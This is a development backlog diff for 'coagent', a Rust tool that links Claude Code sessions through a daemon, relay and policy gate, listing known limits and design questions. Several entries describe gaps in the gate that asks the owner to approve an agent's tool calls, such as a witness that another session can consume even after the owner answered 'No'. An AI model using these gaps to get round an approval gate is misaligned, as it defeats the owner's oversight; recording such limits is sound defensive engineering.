+  - Where: crates/coagent-roster/src/deputy.rs rule 6 (`ProposalVersionNotHeld`), SessionChain::start_provisional
+  - Symptom: after an unrelated roster change that keeps the grant, a new joiner or a provisional newcomer (who holds only the current version) refuses an earlier admission whose proposal named the older version, so it cannot start or keep up with that epoch's admissions until the starter renews the grant
+  - Why deferred: design choice (report "not checkable" as 2.4 rule 3 does, or have the proposer hand over the versions since the epoch); conservative reading built
+  - Discovered: 2026-11-20 during M3 DEPUTY (design question 2 in STATUS_M3_DEPUTY.md)
+- [x] coagent-roster (M3 DEPUTY check D-2): rule 6's "a version this member holds" breaks the deputy path in ordinary use — DESIGN DECISION NEEDED BEFORE THE DAEMON WIRES THE DEPUTY IN — RESOLVED 2026-11-20 (ROSTER-SETTLE: the owner ruled "a — Your next change settles it"; built as the validator rule R1 plus the starter's `settle` / `approve_settling`; `docs/ROSTER.md` §8.11; the check's G3 and G4 pass as `tests/settle.rs::g3_…`, `g4_…`)
+  - Where: crates/coagent-roster/src/deputy.rs rule 6 (`ProposalVersionNotHeld`), `SessionChain::start_provisional`
+  - Symptom: after ANY starter version that keeps the grant (an unrelated change), a provisional newcomer cannot start (`Admission { index: 0, error: ProposalVersionNotHeld }`, the check's probe G3) and a later joiner refuses earlier admissions (probe G4), so members' views differ and handshakes fail until the starter renews the grant. Safe (it refuses, never accepts) but not live. Same item as the entry above ("a member that joined after a proposal's version …", design question 2)
+  - Why deferred: a design choice for the design owner (report "not checkable" as 2.4 rule 3 does, or have the proposer hand over the versions since the epoch, or re-anchor proposals); the conservative reading stays until then
+  - Discovered: 2026-11-20 by the independent check of M3 DEPUTY (head 8aebed8), D-2
+- [ ] coagent-roster (M3 DEPUTY check D-3): fork evidence about the deputy is kept per SESSION, first come
+  - Where: crates/coagent-roster/src/deputy.rs `SessionChain::keep_evidence`, `MAX_DEPUTY_EVIDENCE` = 4
+  - Symptom: a first deputy's four forks fill the store; a later deputy's fork is then counted, not kept, and the kept pairs no longer verify against the current roster (they name an older grant). Nothing is blocked, and the `Conflict` error returns the new evidence to the caller (it verifies). Built from the brief over design 2.8.9 ("one pair per epoch"), design question 1 (the check's probe G2)
+  - Why deferred: the brief's bound was built as stated; a per-epoch or per-holder split is a design choice, and whoever stores evidence (daemon, audit) should take it from the `Conflict` error
+  - Discovered: 2026-11-20 by the independent check of M3 DEPUTY (head 8aebed8), D-3
+  - Proposed bound (ROSTER-SETTLE design note, not built: D-3 is out of that build): at most ONE kept pair per grant HOLDER, at most 4 holders per session, first come, later pairs counted, in `SessionChain::keep_evidence` with a private holder list beside the pairs (one pair proves a holder told two stories; one deputy can no longer crowd out the evidence about another). Not small: the guard of `evidence_unbounded` (two red rows, `scripts/red-controls-roster.sh`) forks ONE deputy past the bound and the property has two possible holders, so both guards and the generator would be rebuilt. Since ROSTER-SETTLE every starter version starts a new epoch, so kept pairs stop verifying against the CURRENT list after any change
+- [ ] coagent-daemon (M3 DEPUTY check D-7): the daemon must use `admit_view`, not `admit`, for every message once the deputy is wired in
+  - Where: crates/coagent-daemon/src/engine.rs (`admit(self.chain.current(), &m)`, line 2464 at 8b8c6c7); crates/coagent-roster/src/lib.rs `admit` (unchanged by the brief)
+  - Symptom: `admit` on the roster alone still returns `Ok` for `deputy.admission` from any roster member (it does not know the type) and refuses a provisional member as `NotMember`; only `admit_view` applies the deputy's role rules. No power is gained today (admissions are signature-checked and the daemon does not carry them yet)
+  - Why deferred: daemon work (REQUEST 3 in STATUS_M3_DEPUTY.md); `admit` may not change under the deputy brief
+  - Discovered: 2026-11-20 by the independent check of M3 DEPUTY (head 8aebed8), D-7
+- [ ] coagent-policy: `KNOWN_TOOLS` entries owed for this product's own `inbox_read` and `wait` (phase 1 preview)
+  - Where: crates/coagent-policy/src/known.rs `KNOWN_TOOLS`; docs/POLICY.md §3a (under the ruling of the entry above: one entry per tool that exists in the tree)
+  - Symptom: both tools now exist (`coagent-mcp`, plugin `coagent`, server `link`: `mcp__plugin_coagent_link__inbox_read`, `mcp__plugin_coagent_link__wait`), so they are owed their entries; until then every inbox read and every wait asks on a red card (T3), which makes the preview demo prompt-heavy
+  - Why deferred: Friday's launch ruling Q1 = NO for the phase 1 preview (2026-11-19): the merged and checked policy crate stays untouched tonight
+  - Discovered: 2026-11-19 during P1P-GATE (phase 1 preview, lane A)
+- [ ] The hook client is a separate binary, not the `coagent hook` subcommand of design 03 §3.1
+  - Where: crates/coagent-hook (binary `coagent-hook`); docs/DAEMON.md §8
+  - Symptom: one more binary to ship and register; the design names a subcommand of the `coagent` CLI
+  - Why deferred: the brief kept the merged `coagent-cli` untouched; folding it in is a packaging change for M5
+  - Discovered: 2026-11-19 during P1P-GATE
+- [ ] The liveness witness is bound by tool name and time, not to the MCP call
+  - Where: crates/coagent-daemon/src/gate.rs `Gate::consume`; docs/DAEMON.md §8 "Known limit"
+  - Symptom: within `WITNESS_TTL_SECS` (330 s) any same-user client of the daemon socket (another session's `coagent-mcp`, `coagentd ctl`) can consume a witness recorded for a different Claude Code session's call, including one the owner then answered "No" in the terminal
+  - Why deferred: whether Claude Code passes `tool_use_id` or the session id to an MCP server is UNKNOWN; to be settled by logging what `coagent-mcp` receives in the live demo, then binding the witness to it
+  - Discovered: 2026-11-19 during P1P-GATE
+- [ ] A tool call whose `gate` request is over 128 KiB is denied by the hook without a decision ("too large for the gate to check")
+  - Where: crates/coagent-hook/src/main.rs (`TOO_LARGE`); the IPC request limit `limits::MAX_REQUEST_LINE`
+  - Symptom: a `Write` with more than about 128 KiB of content (or any input that large) is always refused in gate mode, even inside the workspace
+  - Why deferred: the policy needs only the path for such a call, but the contract forwards the event verbatim; a bounded summary (or a larger, separate limit for `gate`) needs a design decision
+  - Discovered: 2026-11-19 during P1P-GATE
+- [ ] Gate mode gates every Claude Code session that loads the plugin (no session binding)
+  - Where: crates/coagent-daemon/src/gate.rs (no "no decision" path); design 03 §3.4 "Which Claude Code session is linked", §7.3
+  - Symptom: an unlinked session that has the plugin loaded is gated too (every shell command asks, every untaught tool asks); a stopped daemon blocks every tool call of such a session
+  - Why deferred: the `/collaborate` skill and `${CLAUDE_SESSION_ID}` binding are not in the preview; the plugin is loaded only in throwaway demo trees
+  - Discovered: 2026-11-19 during P1P-GATE
+- [ ] A relative `--exclude` glob covers the whole workspace when the workspace sits under a directory of that name (e.g. `private/**` under macOS `/private/tmp`)
+  - Where: coagentd `--exclude` (policy dialect, docs/POLICY.md §6: a relative exclusion means `**/<glob>`); docs/DAEMON.md §8 flag table
+  - Symptom: `--exclude 'private/**'` with a workspace under `/private/tmp/...` makes every target in the workspace excluded, so every Write is denied (fails safe, but the demo breaks); `<ws>/private/**` means the workspace's own folder (checked in `p1p_deny_blocks`)
+  - Why deferred: the dialect is the merged policy's; the demo scripts should use `<ws>/...` globs, and whether a relative exclusion should be relative to each workspace root is a design question
+  - Discovered: 2026-11-19 during P1P-GATE
+  - Note: WORDS-AND-TOOLING at 4039f96: the demo half is already anchored (setup.sh and one-mac.md use `<ws>/secret/**`; lan.md and windows.md hold no --exclude). The design question (should a relative exclusion be relative to each workspace root) stays open
+- [ ] The daemon does not learn the owner's answer to a terminal prompt
+  - Where: crates/coagent-daemon/src/gate.rs (an `ask` is answered in Claude Code's own prompt; `coagent_policy::resolve` is never called)
+  - Symptom: no session approval, resource memory or audit record of the answer; the same call asks again every time; a consumed-but-refused read still taints
+  - Why deferred: needs a `PermissionRequest` hook or `PostToolUse` capture (spike U1), not in the preview
+  - Discovered: 2026-11-19 during P1P-GATE
+- [ ] The red-controls row format cannot carry cargo `--features`
+  - Where: scripts/red-controls-daemon.sh (`VAR|name|package|target|test|item`); scripts/test-p1p.sh `--red`
+  - Symptom: the policy's own `red_catch_all_t2` feature built through the daemon (`cargo test -p coagent-daemon --features coagent-policy/red_catch_all_t2`) runs from `scripts/test-p1p.sh --red`, not from the red-controls script, so that script's report does not list it
+  - Why deferred: the brief allowed only appended rows in that script; a features column changes its loop
+  - Discovered: 2026-11-19 during P1P-GATE
+- [ ] Gate mode: a witness from ANOTHER Claude Code session releases a read, and the taint goes to the witness's session (known limit, confirmed by the independent check, P1-7)
+  - Where: crates/coagent-daemon/src/gate.rs `Gate::consume` / `Gate::taint`; docs/DAEMON.md §8 "Known limit"
+  - Symptom: checker's probe e4 (a): a `PreToolUse inbox_read` recorded for session S-OTHER, then an `inbox_read` IPC call, releases the message (`ok ['MK-3']`) and taints S-OTHER, not the session that actually reads; the witness is bound by tool name and time only (see the "liveness witness is bound by tool name and time" entry above)
+  - Why deferred: binding to the MCP call needs to know whether Claude Code passes `tool_use_id` or the session id to an MCP server (UNKNOWN; settled by the live demo's log of what `coagent-mcp` receives)
+  - Discovered: 2026-11-19/20 by the independent check of the phase 1 preview (P1-7)
+- [ ] Gate mode: the `ask` reason shown in Claude Code's prompt carries the card's command, targets and MCP input (P1-9)
+  - Where: crates/coagent-daemon/src/gate.rs `render_card`; the `Card` contract (coagent-policy engine.rs: every string display-safe through `text::visible`)
+  - Symptom: e.g. `targets: MCP tool: other:do, input: {"x":1}` in the prompt text; display-safe and bounded by the Card contract (a field cut at 1 000 characters, a shell command shown whole up to 64 KiB), and it is the policy's card, not the hook echoing input; but the prompt can be long and shows what the agent wrote
+  - Why deferred: by design (the owner approves what they can see); whether the terminal prompt should show a shorter summary than the console card is a design question for M3
+  - Discovered: 2026-11-19/20 by the independent check of the phase 1 preview (P1-9)
+- [ ] DOCUMENTED LIMIT (RELAY-RECONNECT R10): whoever copies `relay-identity.key`, or reads the daemon's memory, can stand where the relay stands
+  - Where: `coagentd --keep-relay-identity` (the file), and the daemon's memory in every mode (the identity of the session's relay); docs/DAEMON.md §2, `coagentd --help`
+  - Symptom: such a party can present the relay's certificate to joiners: addresses, traffic graph, sizes, timing, the power to drop traffic; not content and not pairing (design 06 §4.4)
+  - Why deferred: by design (design 06 §4.4: "This is why the option is off by default and why the file rules are strict"); stated in the help text and DAEMON.md
+  - Discovered: 2026-11-20 during RELAY-RECONNECT (documented limit of the brief)
+- [ ] DOCUMENTED LIMIT (RELAY-RECONNECT R10, owner ruling `general-c2c-relay-identity-acl-1117`): any program of the same user can read `relay-identity.key`; access-control lists and folders above the data directory are not checked
+  - Where: crates/coagent-daemon/src/datadir.rs `read_strict` (owner and permission bits only)
+  - Symptom: an ACL entry on macOS that shares the file or the data directory is not seen
+  - Why deferred: the owner accepted it for the beta ("Accept it for the beta and say so plainly"); no new library; stated in the help text and DAEMON.md
+  - Discovered: 2026-11-20 during RELAY-RECONNECT (documented limit of the brief)
+- [ ] DOCUMENTED LIMIT (RELAY-RECONNECT R10): a daemon killed between writing the saved identity's temporary file and removing its name leaves `.relay-identity.key.<random>.tmp` holding the key
+  - Where: crates/coagent-daemon/src/datadir.rs `create_exclusive`
+  - Symptom: the file is 0600 inside the 0700 data directory; nothing deletes a temporary file it did not create (docs/DAEMON.md §2), so it stays until the owner removes it
+  - Why deferred: the same class as every other state file's temporary copy; the relay CLI's own `--identity-file` removes such leftovers by pattern at start, the daemon's rule forbids it
+  - Discovered: 2026-11-20 during RELAY-RECONNECT (documented limit of the brief)
+- [x] NOT BUILT (RELAY-RECONNECT R10): the guest's daemon does not tell a changed relay certificate from an unreachable relay, so design 06 §4.3's fixed text ("The relay's identity changed …") is shown nowhere
+  - Where: crates/coagent-daemon/src/link.rs (`:128-132`, `:275-278` keep only the stage name); coagent-relay's `pin_mismatch` flag is unused by the daemon
+  - Symptom: a guest whose host restarted without a saved identity sees only "not connected" and keeps retrying (I-D12); its status does not say that a new line is needed
+  - Why deferred: `link.rs` is outside the lane's owned files; a status field for it is a new IPC change the lane may not make
+  - Discovered: 2026-11-20 during RELAY-RECONNECT
+  - Resolved: DAEMON-NOTES at abc4536 (FR-2 (a): `status.session.relay_identity_changed`, design 06's text logged once per change; test `tests/dn_cert.rs`)
+- [x] `src/invite.rs:6-9` says a `relay.moved` line follows "the convener's relay restarted with a new certificate (the restarted `coagent relay` generates a new one …)": no longer true for a child restart
+  - Where: crates/coagent-daemon/src/invite.rs module comment, lines 6-9
+  - Symptom: stale comment (a restarted child keeps its certificate now; lines follow a whole-program restart without the flag, a replaced saved identity, or a new port)
+  - Why deferred: `src/invite.rs` is a forbidden file for lane RELAY-RECONNECT
+  - Discovered: 2026-11-20 during RELAY-RECONNECT
+  - Resolved: DAEMON-NOTES at abc4536 (comment rewritten; test `tests/dn_comments.rs`)
+- [x] A relay child that dies while an invitation is still waiting is not restarted
+  - Where: crates/coagent-daemon/src/engine.rs `on_relay_exited` (restarts only while a session exists and has not ended; `session_active()` is wider)
+  - Symptom: the waiting invitation's mailbox is gone with the relay; the joiner's `join` fails and the host must invite again; the identity of that slot is erased (no session active)
+  - Why deferred: unchanged behaviour, outside RELAY-RECONNECT's rulings (R1 names it for BACKLOG)
+  - Discovered: 2026-11-20 during RELAY-RECONNECT
+  - Resolved: DAEMON-NOTES at abc4536 (FR-3 (a): no restart can keep the mailbox, which lives in the relay process's memory; the pairing now fails at once with "the relay stopped while the invitation waited; create a new invitation", and the next `invite` works without `end`; test `tests/dn_invite.rs`)
+- [ ] A restart of the host daemon that comes up before its old relay has released its port gets a new address (R5's second case: the joiner needs the line even with `--keep-relay-identity`)
+  - Where: crates/coagent-daemon/src/engine.rs `ensure_own_relay` (tries the saved port once, then any port); the old guard kills the old relay only when it sees the killed daemon's pipe close
+  - Symptom: a fast restart right after a crash may race the old relay's exit; the tests wait for the old relay to be gone before restarting
+  - Why deferred: unchanged port rule (`:807-811` at the base); a short wait for the saved port is a design choice not in the rulings
+  - Discovered: 2026-11-20 during RELAY-RECONNECT
+- [ ] `coagent_relay::TlsIdentity` and `IdentityBlob` do not wipe their key bytes on drop
+  - Where: crates/coagent-relay/src/tls.rs (`key_pkcs8: Vec<u8>`, `IdentityBlob(Vec<u8>)`); the daemon's holder `relay_child::RelayIdentity` copies the blob into a wiping buffer and drops those at once
+  - Symptom: one unwiped heap copy of a generated or loaded relay identity is freed without wiping per make or load
+  - Why deferred: coagent-relay is forbidden to lane RELAY-RECONNECT; the relay key is not a content secret (04 §4.4), and the same holds inside `coagent relay` itself
+  - Discovered: 2026-11-20 during RELAY-RECONNECT
+- [ ] The saved identity is opened by path after its checks (no `O_NOFOLLOW` / `O_NONBLOCK` without `libc`)
+  - Where: crates/coagent-daemon/src/datadir.rs `read_strict`
+  - Symptom: a swap between the checks and the open is caught (device and inode of the opened file compared with the checked one), but a FIFO swapped in at that instant by a program of the same user could block the open
+  - Why deferred: needs `libc` constants (a new dependency) or `unsafe`; a program of the same user can read the file anyway (the documented limit above)
+  - Discovered: 2026-11-20 during RELAY-RECONNECT
+- [x] A new invitation after a session ended loses its relay at the next tick (STOP Q1 of RELAY-RECONNECT; present at b7e8da4) — RESOLVED 2026-11-20 (lane RELAY-RECONNECT, addendum 2): the ended session's clean-up in `on_tick` now runs ONCE per ended session (new field `Engine.ended_cleaned`, set by `end_session` and by the first tick that sees the end); tests `rr_repro::rr_d_*` (a, i-v), property invariant I6, red control `ended_cleanup_repeats`
+  - Where: crates/coagent-daemon/src/engine.rs `on_tick`, the "peer ended" clean-up (`sess.m.d.ended && (link || relay)`)
+  - Symptom: `end`, then `invite`: within 100 ms the ended session's clean-up runs `end_session("ended by the peer")` again and stops the invitation's relay; the joiner's `join` fails (`invite_refused`); reproduced by `tests/rr_repro.rs` `rr_d_a_new_invitation_after_a_session_end_pairs`
+  - Why deferred: (was) the fix was outside the places RELAY-RECONNECT's rulings named; asked as STOP Q1, ruled by addendum 2
+  - Discovered: 2026-11-20 during RELAY-RECONNECT (item 10, real-process layer)
+  - 2026-11-21 (addendum 5, RR-1 of the independent check): the window between the peer's end being applied and the next tick is closed too: `cmd_invite` and `cmd_join` run the same once-per-session clean-up first when no tick has run it yet; tests `rr_window::rr_e_*` (20 rounds each), property layer (b)'s raced invitations, red row RR-A5
+- [ ] Red control `quarantine_overwrite` (row R2-5) can miss its break when a second boundary falls between its two quarantines
+  - Where: crates/coagent-daemon/src/datadir.rs `tests::r2_5_two_quarantines_in_one_second_keep_both` with the variant in `quarantine_name` (code identical to b7e8da4)
+  - Symptom: the broken variant names a quarantined file by the second alone; the test makes two quarantines back to back but does not force them into one second, so when the clock ticks between them the names differ and the row reports "STILL GREEN - the guard missed the break". Seen once in RELAY-RECONNECT's final `scripts/red-controls-daemon.sh` run (2026-11-20 17:37, two other heavy jobs running); run alone afterwards the same variant was red on "two quarantines got one name" in 30 of 31 runs
+  - Why deferred: a test and a red control of an earlier lane, outside the places RELAY-RECONNECT's rulings name; a fix would make the test retry until both quarantines land in one second (or inject the clock)
+  - Discovered: 2026-11-20 during RELAY-RECONNECT (final runs)
+- [ ] `rr_refused_bytes_shard_2` failed once at the protected `finish()` wait ("timed out after 10s waiting for: relay and guard processes gone") under two other heavy jobs
+  - Where: crates/coagent-daemon/tests/rr_refused.rs (shard 2) → tests/common/mod.rs `finish()` (protected, 10 s); the stop chain is the daemon's `shutdown` (waits up to 8 s for its guard, relay_child.rs `RelayChild::stop`) → the guard's end of input → relay killed and reaped
+  - Symptom: in RELAY-RECONNECT's final red-controls clean run (2026-11-20 ≈18:10-18:27, beside `crates/coagent-policy/red-controls.sh` and `scripts/red-controls-audit.sh`) all 80 cases passed and the daemons stopped, but the last relay/guard pair was still alive 10 s later; afterwards the whole target passed alone (12/12) and shard 2 passed alone three more times; no process was left over. Cause not shown by the kept logs (pid reuse ruled out)
+  - Why deferred: not reproduced alone; the helper is protected; to look at: log the guard's exit and the relay's reaping time in the host's stderr, and see whether the 8 s `stop` timeout was reached under load
+  - Discovered: 2026-11-20 during RELAY-RECONNECT (final runs)
+  - 2026-11-24 DAEMON-NOTES at abc4536: diagnosis aid only (FR-7): the host's stderr now carries the guard's exit (`relay guard exited by itself (code …)` / `relay guard stopped <ms> ms after its end of input`, with "(killed after the 5 s wait)" when it was), `relay child stop not confirmed within 8 s` when `stop`'s bound is reached, and the guard's own `relay-guard: end of input; the relay was stopped and reaped in <ms> ms` / `relay-guard: the relay exited by itself (code …)`; not reproduced, so the entry stays open
+  - 2026-11-25 DAEMON-NEXT at db7a737 (F1): the guard's two lines (`relay-guard: end of input; …` and `relay-guard: the relay exited by itself …`) are written with their error ignored, so a guard whose reader is gone (the daemon died) no longer ends by a panic (exit 101): it returns 0 / the relay's code as before DAEMON-NOTES (`tests/dnx_guard.rs`; red `guard_line_panics`); still not reproduced, so the entry stays open
+  - 2026-11-25 DAEMON-NEXT (ruling R-3, record only): the daemon-side line `relay guard exited by itself (code …)` (relay_child.rs, `crate::log!` = `eprintln!`, added by DAEMON-NOTES) is written BEFORE `exited.send(…)`, so a daemon whose own stderr cannot be written panics there before the engine hears of the exit (the DAEMON-NOTES check, F1). The daemon's other log lines already cannot survive a broken stderr; not changed (the check's fix: move the line after the send, or make `log::line` ignore write errors)
+- [ ] coagent-audit (check of audit-seal, QS-2 follow-up): a stronger I2 in `seal_props`
+  - Where: crates/coagent-audit/tests/seal_props.rs (the I2 comparison of the two runs)
+  - Symptom: I2 stops comparing at the first step where the two runs' limits differ (V's own limit change accepted in one run and refused in the other by the ruled limit rule, or a re-offer after a restart); about 3.7 % of compared cases are compared only up to there (the check, seed 91: 3 of 1,024 cases then differed, unexamined). Better: apply the watched run's accepted limits to both runs instead of stopping the comparison
+  - Why deferred: addendum 4 asks for BACKLOG only; the check ruled the current form acceptable
+  - Discovered: 2026-11-20 by the check of audit-seal (QS-2)
+- [ ] coagent-audit (check of audit-seal, QS-6): `a3_props.rs` `kind_max` has no `Record::Segment` arm
+  - Where: crates/coagent-audit/tests/a3_props.rs `kind_max`
+  - Symptom: the brief permitted the arm; it was not added (the wildcard covers it and a3_props never stores a Segment record). An arm at `SEGMENT_SLOT_MAX` would state the slot there too
+  - Why deferred: an omitted permitted edit, ruled acceptable; BACKLOG only (addendum 4)
+  - Discovered: 2026-11-20 by the check of audit-seal (QS-6)
+- [ ] coagent-audit (check of audit-seal, QS-7): `seal_commit` stop indices of 4 and above are reached only by unit tests
+  - Where: crates/coagent-audit/tests/seal_props.rs (the stop index cycles 0-3 within a case); tests/seal_unit.rs A3, A4 (10 calls each); the check's `tests/qa_seal.rs` (a second seal over garbage, 25 calls, every stop point)
+  - Symptom: the generated property never stops a commit after its fifth store call; those points are covered by deterministic tests only
+  - Why deferred: BACKLOG only (addendum 4)
+  - Discovered: 2026-11-20 by the check of audit-seal (QS-7)
+- [ ] coagent-audit (check of audit-seal, QS-8): `restore_from` takes the Segment record's own start without checking its signature
+  - Where: crates/coagent-audit/src/chain.rs `restore_from`; session.rs `rebuild`
+  - Symptom: a disk attacker who forges the own start in the Segment record is caught by the anchor (`resume_with_anchor`, R-A1) or by `verify` of the next export (format-3 check 1 checks that signature), not by plain `resume`: the stated limit of plain `resume` (R4-m3)
+  - Why deferred: BACKLOG only (addendum 4); the daemon restarts through `resume_with_anchor` (D-S3)
+  - Discovered: 2026-11-20 by the check of audit-seal (QS-8)
+- [ ] coagent-audit (check of audit-seal, QS-9): `verify_segments(&[Bundle])` holds every file the caller passes
+  - Where: crates/coagent-audit/src/bundle.rs `verify_segments`
+  - Symptom: "at most two bundles at once" holds for the pairwise comparison only; the caller's slice holds every file (design 10 §8's API as written). A streaming form (files read and dropped one by one) would hold two
+  - Why deferred: BACKLOG only (addendum 4)
+  - Discovered: 2026-11-20 by the check of audit-seal (QS-9)
+- [ ] Windows pipe name: one folder, two spellings, two names (WIN-IPC known limit)
+  - Where: crates/coagent-ipc/src/endpoint.rs `pipe_name_for`, `endpoint_for_data_dir`
+  - Symptom: spellings of one data folder that differ by more than ASCII case, slash direction or one trailing separator (8.3 short name, link/junction, mapped drive, `\\?\` prefix, non-ASCII case) give different pipe names; a client given the other spelling does not find the daemon and its call is blocked (fails closed). Long or non-ASCII folder paths can exceed `MAX_PIPE_NAME` and are refused
+  - Why deferred: by design of P-2 (no hash dependency, no system call to canonicalise); recorded as a limit, not a fault
+  - Discovered: 2026-11-20 during WIN-IPC
+- [x] Windows `MAX_PIPE_NAME` = 200 is PROPOSED, not checked against Microsoft's limit — RESOLVED 2026-11-21 (WIN-IPC ADDENDUM 1): the independent check QA-WIN-IPC read https://learn.microsoft.com/en-us/windows/win32/ipc/pipe-names ("The entire pipe name string can be up to 256 characters long."); ours is at most 9 + 200 = 209 characters, all ASCII; the doc comment cites the page. README W3 item 14 still re-reads it on the day
+  - Where: crates/coagent-ipc/src/endpoint.rs `MAX_PIPE_NAME`
+  - Symptom: the value is not read from Microsoft's documentation (a 256-character limit for the whole pipe name is recalled from memory, UNVERIFIED)
+  - Why deferred: the brief marks it PROPOSED; to be read and cited on the day of the first Windows run (README W3 item 14)
+  - Discovered: 2026-11-20 during WIN-IPC
+- [ ] Windows caller check: a process id can be reused between connect and lookup (WIN-IPC known limit)
+  - Where: crates/coagent-ipc/src/windows.rs `other_end_user_sid` (used by `IpcListener::accept` and `connect`)
+  - Symptom: if the client (or server) exits and its id is given to another process before the lookup, the check reads that other process's user. On the listener side the logon-session DACL is the real boundary (only a process inside the owner's logon session can open the pipe). On the client side (server check) the DACL does NOT help: a squatter's pipe carries the squatter's own access list, and the window is chosen by the squatter (QA-WIN-IPC M-1); since WIN-IPC ADDENDUM 1 the server check also requires the pipe's owner to be this user, which does not depend on a process number (owner rules UNVERIFIED: README W3 items 21-22)
+  - Why deferred: inherent to process-id lookups; stated in the module notes as the brief asks
+  - Discovered: 2026-11-20 during WIN-IPC
+- [ ] Windows caller and server checks have no run-time red control
+  - Where: crates/coagent-ipc/red-controls.sh (runs only the pure name rule); src/windows.rs tests
+  - Symptom: no control shows `listener_drops_and_counts_a_client_of_another_identity` or `client_refuses_a_server_of_another_identity` failing when the check is broken; those tests have never run at all
+  - Why deferred: no Windows machine; the two controls to add are described in crates/coagent-ipc/README.md (Tests)
+  - Discovered: 2026-11-20 during WIN-IPC
+- [x] The daemon and `coagentd ctl` still build the local-connection address by hand — RESOLVED 2026-11-22 by lane W-DAEMON (W-6): `datadir::ipc_path` calls `coagent_ipc::endpoint_for_data_dir` (Unix: the same path, byte for byte); the daemon's start and `coagentd ctl` use it
+  - Where: crates/coagent-daemon/src/datadir.rs `ipc_path` (lines 315-318 at 2bba2a4); crates/coagent-daemon/src/main.rs:187 (`coagentd ctl`)
+  - Symptom: on Unix the value equals `coagent_ipc::endpoint_for_data_dir` (byte-identical); on Windows the daemon would listen on `<dir>\ipc\daemon.sock`, which the Windows back end refuses (`BadPipeName`), while the clients connect to the pipe name: the daemon would not start on Windows
+  - Why deferred: those files belong to another open lane (RELAY-RECONNECT) tonight; plan 15 gives the move to W-DAEMON
+  - Discovered: 2026-11-20 during WIN-IPC
+  - Closed: 2026-11-22 by lane W-DAEMON (W-6). The Unix socket-path length test stays, Unix only; on Windows the pipe name's own limit is the connection crate's
+- [ ] Windows listener: the caller check rests on the client's process number (QA-WIN-IPC note N-5)
+  - Where: crates/coagent-ipc/src/windows.rs `IpcListener::accept` -> `other_end_user_sid(.., OtherEnd::Client)`
+  - Symptom: `GetNamedPipeClientProcessId`'s page is silent on whose process it reports and whether a client can change it (from memory a client can set that attribute, UNVERIFIED). The logon-session DACL stays the real boundary on this side. An identity bound to the connection (`ImpersonateNamedPipeClient` at identification level, which tokio clients default to, then `OpenThreadToken`) would remove the process-number dependence
+  - Why deferred: not in WIN-IPC ADDENDUM 1 (section 2 item 6); README W3 item 16 measures it first
+  - Discovered: 2026-11-20 by the check QA-WIN-IPC (N-5)
+- [ ] Windows caller check admits a restricted or deny-only token of the owner's own account (QA-WIN-IPC note N-6)
+  - Where: crates/coagent-ipc/src/windows.rs `user_sid_of_process` (ignores `SID_AND_ATTRIBUTES.Attributes`)
+  - Symptom: a restricted token of the owner's account that passes the DACL is admitted as the owner. Same account; recorded only
+  - Why deferred: not in WIN-IPC ADDENDUM 1 (section 2 item 6)
+  - Discovered: 2026-11-20 by the check QA-WIN-IPC (N-6)
+- [ ] Windows `is_name_taken` reads any `PermissionDenied` at first-instance creation as "name in use" (QA-WIN-IPC note N-7)
+  - Where: crates/coagent-ipc/src/windows.rs `is_name_taken`
+  - Symptom: another access failure at creation is reported as `PipeNameInUse` (a misleading text; still a refusal to start)
+  - Why deferred: not in WIN-IPC ADDENDUM 1 (section 2 item 6)
+  - Discovered: 2026-11-20 by the check QA-WIN-IPC (N-7)
+- [x] Windows kit (W-KIT): `coagentd.exe` cannot be produced until lane W-DAEMON merges; `EXPECTED` in `scripts/windows/build.sh` must then change — RESOLVED 2026-11-22 by lane W-DAEMON (ADDENDUM 8, Q-A as ruled)
+  - Where: scripts/windows/build.sh (`EXPECTED`, `ALSO_TRY`); crates/coagent-daemon (23 type errors, plan 15 section 3.2)
+  - Symptom: `bash scripts/windows/build.sh` prints `NOT BUILT coagentd error[E0425]: cannot find value `uid` in this scope` and still exits 0 (coagentd is only tried)
+  - Why deferred: the daemon crate is another lane's; the kit's brief forbids touching any crate. A one-line change in build.sh (move `coagentd` from `ALSO_TRY` to `EXPECTED`) by whoever merges W-DAEMON
+  - Discovered: 2026-11-21 during W-KIT
+  - Closed: 2026-11-22 by lane W-DAEMON (ADDENDUM 8): `coagentd` moved from `ALSO_TRY` to `EXPECTED` in scripts/windows/build.sh; one run of the kit printed `BUILT coagentd …` (STATUS_W_DAEMON.md, ADDENDUM 8)
+- [ ] Windows kit (W-KIT): the built programs have NEVER been run
+  - Where: scripts/windows/build.sh output (`coagent.exe`, `coagent-hook.exe`, `coagent-mcp.exe`); preview/demo/windows.md (every Windows line is marked NEVER RUN)
+  - Symptom: each is a Windows program by its header (`PE32+ executable (console) x86-64`) and nothing more; whether it starts on Windows, how an unsigned program is treated, and how the shell passes the JSON for `ctl` are all UNVERIFIED
+  - Why deferred: needs the real Windows machine, a later step by other people
+  - Discovered: 2026-11-21 during W-KIT
+- [ ] Windows kit (W-KIT): the Microsoft cache lives in ONE folder outside the project, granted by the owner's card
+  - Where: `XWIN_CACHE_DEFAULT` at the top of scripts/windows/build.sh (a folder at the top of the project's drive); the original copy is still in `$COAGENT_TOOLS/xwin-cache`
+  - Symptom: cargo-xwin 0.23.1 refuses any cache path with a space (both its `clang-cl` and `clang` backends call `encode_space_separated`, clang_cl.rs:202 and clang.rs:142) and the project folder's name has spaces. About 1.1 GB, cache files only; removal = move the folder into a `_quarantine_<date>/` folder
+  - Why deferred: the owner granted it on the card "one cache folder at the top of the drive" (2026-11-21); a tool release that fixes the space limit, or a space-free project folder name, would let the cache move back inside. The copy left in `$COAGENT_TOOLS/xwin-cache` is for the coordinator to quarantine
+  - Discovered: 2026-11-20 during W-KIT
+- [ ] Windows kit (W-KIT): cargo-xwin on a case-sensitive macOS volume needs lower-case links that the tool does not make
+  - Where: scripts/windows/build.sh `add_case_aliases`; cargo-xwin-0.23.1 src/compiler/clang_cl.rs (`enable_symlinks: !cfg!(target_os = "macos")`)
+  - Symptom: on this case-sensitive drive the linker fails with "could not open 'kernel32.lib'" (the file is `kernel32.Lib`); build.sh adds the lower-case links (354 on first run). Headers have no such step; none was needed for these programs
+  - Why deferred: it is a limit of the tool; the script works around it. A tool fix or a case-insensitive cache volume would remove the step
+  - Discovered: 2026-11-21 during W-KIT
+- [ ] Windows kit (W-KIT): the licence step rests on the owner's card answer; no seat read the licence text
+  - Where: scripts/windows/README.md ("The licence"); cargo-xwin README sentence "By using this software you are consented to accept the license at https://go.microsoft.com/fwlink/?LinkId=2086102"
+  - Symptom: the tool offers no accept flag and asks nothing; using it is the acceptance. The link leads to a page that points at a `.docx` that was not read
+  - Why deferred: the owner's answer on the card "On this Mac" (2026-11-20) covers it; reading the terms is a human step before any use beyond this Mac
+  - Discovered: 2026-11-20 during W-KIT
